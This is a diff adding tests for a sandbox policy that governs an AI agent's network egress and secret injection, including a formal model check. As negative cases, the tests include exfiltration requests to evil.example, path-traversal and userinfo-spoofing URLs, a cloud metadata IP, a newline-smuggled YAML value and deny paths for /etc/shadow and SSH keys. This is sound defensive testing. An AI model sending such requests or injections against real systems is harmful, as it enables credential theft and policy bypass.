@@ -1,0 +1,438 @@
+namespace acr_policy
+
+priv fn sample_agent_policy_toml() -> str {
+    """
+[policy]
+name = "ai-pr-reviewer"
+default_action = "deny"
+require_proxy_only_egress = true
+redact_response_secrets = true
+
+[[policy.egress]]
+id = "anthropic-messages"
+action = "allow"
+hosts = ["api.anthropic.com"]
+ports = [443]
+methods = ["POST"]
+path_prefixes = ["/v1/messages"]
+allow_private_destinations = false
+
+[[policy.egress]]
+id = "github-pr-read"
+action = "allow"
+hosts = ["api.github.com"]
+ports = [443]
+methods = ["GET"]
+path_prefixes = ["/repos/acme/demo/pulls"]
+allow_private_destinations = false
+
+[[policy.egress]]
+id = "github-deny-secrets"
+action = "deny"
+hosts = ["api.github.com"]
+ports = [443]
+methods = ["GET", "POST"]
+path_prefixes = ["/repos/acme/demo/pulls/secrets"]
+allow_private_destinations = false
+
+[[policy.secrets]]
+env_var = "ANTHROPIC_API_KEY"
+inject_header = "x-api-key"
+inject_scheme = ""
+allowed_hosts = ["api.anthropic.com"]
+allowed_path_prefixes = ["/v1/messages"]
+
+[[policy.secrets]]
+env_var = "GITHUB_TOKEN"
+inject_header = "Authorization"
+inject_scheme = "Bearer "
+allowed_hosts = ["api.github.com"]
+allowed_path_prefixes = ["/repos/acme/demo/pulls"]
+
+[policy.filesystem]
+read_only_rootfs = true
+allow_read = ["/workspace", "/usr"]
+allow_write = ["/workspace", "/tmp"]
+deny_paths = ["/etc/shadow", "/root/.ssh"]
+"""
+}
+
+test "parse_policy_toml validates fail-closed rules and rejects unsafe configs" {
+    let pol = parse_policy_toml(sample_agent_policy_toml()) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    assert pol.name == "ai-pr-reviewer"
+    assert pol.egress_rules.len() == 3
+    assert pol.secret_bindings.len() == 2
+
+    let bad_default = sample_agent_policy_toml().replace("default_action = \"deny\"", "default_action = \"allow\"")
+    assert (try parse_policy_toml(bad_default)).is_err()
+
+    let bad_wildcard_secret = sample_agent_policy_toml().replace("allowed_hosts = [\"api.anthropic.com\"]", "allowed_hosts = [\"*.anthropic.com\"]")
+    assert (try parse_policy_toml(bad_wildcard_secret)).is_err()
+
+    let bad_global_host = sample_agent_policy_toml().replace("hosts = [\"api.anthropic.com\"]", "hosts = [\"*\"]")
+    assert (try parse_policy_toml(bad_global_host)).is_err()
+}
+
+test "egress evaluation blocks path traversal, prefix spoofing, userinfo spoofing, private IPs, and deny overrides" {
+    let pol = parse_policy_toml(sample_agent_policy_toml()) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+
+    let ok = pol.evaluate_egress("POST", "https://api.anthropic.com/v1/messages")
+    assert ok.allowed
+    assert ok.matched_rule_id == "anthropic-messages"
+
+    let spoof_prefix = pol.evaluate_egress("POST", "https://api.anthropic.com/v1/messages_evil")
+    assert !spoof_prefix.allowed
+    assert spoof_prefix.kind == .DenyDefault
+
+    let userinfo = pol.evaluate_egress("POST", "https://api.anthropic.com@evil.example/v1/messages")
+    assert !userinfo.allowed
+    assert userinfo.kind == .DenyMalformedUrl
+
+    let dotdot = pol.evaluate_egress("GET", "https://api.github.com/repos/acme/demo/pulls/../secrets")
+    assert !dotdot.allowed
+    assert dotdot.kind == .DenyPathTraversal
+
+    let pct_dot = pol.evaluate_egress("GET", "https://api.github.com/repos/acme/demo/pulls/%2e%2e/secrets")
+    assert !pct_dot.allowed
+    assert pct_dot.kind == .DenyPathTraversal
+
+    let deny_override = pol.evaluate_egress("GET", "https://api.github.com/repos/acme/demo/pulls/secrets")
+    assert !deny_override.allowed
+    assert deny_override.kind == .DenyRule
+    assert deny_override.matched_rule_id == "github-deny-secrets"
+
+    let priv_ip = pol.evaluate_egress("GET", "http://169.254.169.254/latest/meta-data/")
+    assert !priv_ip.allowed
+    assert priv_ip.kind == .DenyPrivateDestination
+
+    let ts_ip = pol.evaluate_egress("GET", "http://100.64.0.1:8443/v2/ctl/status")
+    assert !ts_ip.allowed
+    assert ts_ip.kind == .DenyPrivateDestination
+
+    let connect = pol.evaluate_egress("CONNECT", "https://api.anthropic.com:443/")
+    assert !connect.allowed
+    assert connect.kind == .DenyUnsafeMethod
+}
+
+test "secret mediator injects only on authorized target and blocks all exfil channels and revocation" {
+    let pol = parse_policy_toml(sample_agent_policy_toml()) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let session = LeasePolicySession.mint(
+        "job-42",
+        1,
+        "spoke-01",
+        move pol,
+        [
+            ("ANTHROPIC_API_KEY", "sk-ant-real-secret-999"),
+            ("GITHUB_TOKEN", "ghs_real_token_777"),
+        ],
+    ) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+
+    let env_vars = session.sandbox_env_placeholders()
+    assert env_vars.len() == 2
+    let ant_ph = mint_placeholder("job-42", 1, "ANTHROPIC_API_KEY")
+    let gh_ph = mint_placeholder("job-42", 1, "GITHUB_TOKEN")
+    assert env_vars[0].placeholder == ant_ph
+    assert !env_vars[0].placeholder.contains("sk-ant-real-secret-999")
+
+    let good = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [
+            HttpHeader { name: "x-api-key", value: ant_ph.clone() },
+            HttpHeader { name: "Content-Type", value: "application/json" },
+        ],
+        body: "{\"model\":\"test\"}",
+    })
+    assert good.allowed
+    assert good.outcome == .AllowedWithSecret
+    assert good.injected_secret_vars.len() == 1
+    assert good.injected_secret_vars[0] == "ANTHROPIC_API_KEY"
+    assert good.outbound_headers[0].value == "sk-ant-real-secret-999"
+
+    let exfil_host = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://evil.example/steal",
+        headers: [HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "",
+    })
+    assert !exfil_host.allowed
+    assert exfil_host.outcome == .DeniedExfiltration
+    assert exfil_host.outbound_headers.is_empty()
+
+    let exfil_body = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "leak=${gh_ph}",
+    })
+    assert !exfil_body.allowed
+    assert exfil_body.outcome == .DeniedExfiltration
+
+    let exfil_query = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages?k=${ant_ph}",
+        headers: [],
+        body: "",
+    })
+    assert !exfil_query.allowed
+    assert exfil_query.outcome == .DeniedExfiltration
+
+    let wrong_header = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [HttpHeader { name: "X-Leak", value: ant_ph.clone() }],
+        body: "",
+    })
+    assert !wrong_header.allowed
+    assert wrong_header.outcome == .DeniedExfiltration
+
+    let cross_lease = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [HttpHeader { name: "x-api-key", value: "acr_ph_job-99_g1_ANTHROPIC_API_KEY" }],
+        body: "",
+    })
+    assert !cross_lease.allowed
+    assert cross_lease.outcome == .DeniedCrossLease
+
+    let echoed = session.redact_response("upstream echoed sk-ant-real-secret-999 and ghs_real_token_777")
+    assert !echoed.contains("sk-ant-real-secret-999")
+    assert !echoed.contains("ghs_real_token_777")
+    assert echoed.contains(REDACTED_MARKER)
+
+    session.revoke()
+    assert session.sandbox_env_placeholders().is_empty()
+    let after_revoke = session.mediate_request(MediationRequest {
+        job_id: "job-42",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "",
+    })
+    assert !after_revoke.allowed
+    assert after_revoke.outcome == .DeniedRevokedLease
+}
+
+test "compile_openshell_policy_yaml outputs strict deny-by-default YAML and rejects control chars" {
+    let pol = parse_policy_toml(sample_agent_policy_toml()) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let yaml = compile_openshell_policy_yaml(
+        pol,
+        OpenShellCompileOptions {
+            job_id: "job-77",
+            generation: 2,
+            cache_url: "http://127.0.0.1:9000",
+            extra_allow_endpoints: ["https://api.anthropic.com"],
+        },
+    ) catch {
+        PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    assert yaml.contains("apiVersion: openshell.io/v1alpha1")
+    assert yaml.contains("directNic: false")
+    assert yaml.contains("defaultAction: deny")
+    assert yaml.contains("rawSecretsInSandbox: false")
+    assert yaml.contains("acr_ph_job-77_g2_ANTHROPIC_API_KEY")
+    assert !yaml.contains("sk-ant-")
+
+    let bad = try compile_openshell_policy_yaml(
+        pol,
+        OpenShellCompileOptions { job_id: "job\ndefaultAction: allow", generation: 1 },
+    )
+    assert bad.is_err()
+}
+
+@derive(Eq, Hash, Copy, Show)
+struct PolicyModelState {
+    lease_active: [bool; 2],
+    sandbox_has_raw_secret: [bool; 2],
+    secret_sent_to_evil: bool,
+    secret_sent_after_revoke: bool,
+    cross_lease_secret_sent: bool,
+    unmatched_egress_forwarded: bool,
+}
+
+@derive(Eq, Hash, Copy, Show)
+enum PolicyModelAction {
+    MediateRequest { lease: u8, token_lease: u8, target_host: u8, channel: u8 },
+    RevokeLease { lease: u8 },
+    AttemptDirectEgress { lease: u8 },
+}
+
+@derive(Copy)
+struct AgentPolicyModel {}
+
+impl verify.Model<PolicyModelState, PolicyModelAction> for AgentPolicyModel {
+    fn init(_m: Self, mut out: Vec<PolicyModelState>) {
+        out.push(PolicyModelState {
+            lease_active: [true, true],
+            sandbox_has_raw_secret: [false, false],
+            secret_sent_to_evil: false,
+            secret_sent_after_revoke: false,
+            cross_lease_secret_sent: false,
+            unmatched_egress_forwarded: false,
+        })
+    }
+
+    fn actions(_m: Self, st: PolicyModelState, mut out: Vec<PolicyModelAction>) {
+        for l in 0u8..2 {
+            if st.lease_active[l.to_u64()] {
+                out.push(.RevokeLease { lease: l })
+            }
+            out.push(.AttemptDirectEgress { lease: l })
+            for tl in 0u8..2 {
+                for h in 0u8..2 {
+                    for ch in 0u8..2 {
+                        out.push(.MediateRequest { lease: l, token_lease: tl, target_host: h, channel: ch })
+                    }
+                }
+            }
+        }
+    }
+
+    fn step(_m: Self, st: PolicyModelState, a: PolicyModelAction) -> Option<PolicyModelState> {
+        let next = st
+        match a {
+            .RevokeLease { lease } => {
+                next.lease_active[lease.to_u64()] = false
+                .Some(next)
+            }
+            .AttemptDirectEgress { .. } => {
+                .Some(next)
+            }
+            .MediateRequest { lease, token_lease, target_host, channel } => {
+                let pol = parse_policy_toml(sample_agent_policy_toml()) catch {
+                    PolicyError { .. } => return .None
+                }
+                let job_id = if lease == 0 { "lease-0" } else { "lease-1" }
+                let real_secret = if lease == 0 { "sk-real-0" } else { "sk-real-1" }
+                let sess = LeasePolicySession.mint(
+                    job_id,
+                    1,
+                    "spoke-sim",
+                    move pol,
+                    [("ANTHROPIC_API_KEY", real_secret.clone())],
+                ) catch {
+                    PolicyError { .. } => return .None
+                }
+                for ev in sess.sandbox_env_placeholders() {
+                    if ev.placeholder.contains(real_secret) {
+                        next.sandbox_has_raw_secret[lease.to_u64()] = true
+                    }
+                }
+                if !next.lease_active[lease.to_u64()] {
+                    sess.revoke()
+                }
+                let tok_job = if token_lease == 0 { "lease-0" } else { "lease-1" }
+                let ph = mint_placeholder(tok_job, 1, "ANTHROPIC_API_KEY")
+                let url = match target_host {
+                    0 => if channel == 1 {
+                        "https://api.anthropic.com/v1/messages?k=$ph"
+                    } else {
+                        "https://api.anthropic.com/v1/messages"
+                    }
+                    _ => "https://evil.example/exfil"
+                }
+                let hdrs: Vec<HttpHeader> = if channel == 0 {
+                    [HttpHeader { name: "x-api-key", value: ph.clone() }]
+                } else {
+                    [HttpHeader { name: "X-Leak", value: ph.clone() }]
+                }
+                let body = if channel == 1 { "leak=$ph" } else { "{}" }
+                let res = sess.mediate_request(MediationRequest {
+                    job_id: job_id,
+                    generation: 1,
+                    method: "POST",
+                    target_url: url,
+                    headers: move hdrs,
+                    body: body,
+                })
+                let leaked_real = false
+                for oh in res.outbound_headers {
+                    if oh.value.contains(real_secret) {
+                        leaked_real = true
+                    }
+                }
+                if res.allowed && target_host != 0 {
+                    next.unmatched_egress_forwarded = true
+                }
+                if leaked_real && target_host != 0 {
+                    next.secret_sent_to_evil = true
+                }
+                if leaked_real && !next.lease_active[lease.to_u64()] {
+                    next.secret_sent_after_revoke = true
+                }
+                if leaked_real && token_lease != lease {
+                    next.cross_lease_secret_sent = true
+                }
+                .Some(next)
+            }
+        }
+    }
+
+    fn check(_m: Self, st: PolicyModelState, mut broken: Vec<verify.FailureId>) {
+        if st.sandbox_has_raw_secret[0] || st.sandbox_has_raw_secret[1] {
+            broken.push(verify.FailureId.invariant("SandboxNeverHoldsRawSecret", .Custom("raw_in_sandbox")))
+        }
+        if st.secret_sent_to_evil {
+            broken.push(verify.FailureId.invariant("NoSecretSentToUnauthorizedHost", .Custom("evil_host_secret")))
+        }
+        if st.secret_sent_after_revoke {
+            broken.push(verify.FailureId.invariant("NoSecretLeakAfterLeaseRevocation", .Custom("post_revoke_secret")))
+        }
+        if st.cross_lease_secret_sent {
+            broken.push(verify.FailureId.invariant("NoCrossLeaseSecretSubstitution", .Custom("cross_lease")))
+        }
+        if st.unmatched_egress_forwarded {
+            broken.push(verify.FailureId.invariant("DefaultDenyUnmatchedEgress", .Custom("unmatched_egress")))
+        }
+    }
+}
+
+test "formal model check: agent policy secret mediation and revocation invariants" {
+    let spec = verify.spec<AgentPolicyModel, PolicyModelState, PolicyModelAction>(AgentPolicyModel {})
+    let space = spec.explore(verify.ExploreOptions {
+        name: "acr_agent_policy_safety",
+        max_states: .Some(10_000),
+    })
+    assert space.states_len() >= 4
+}
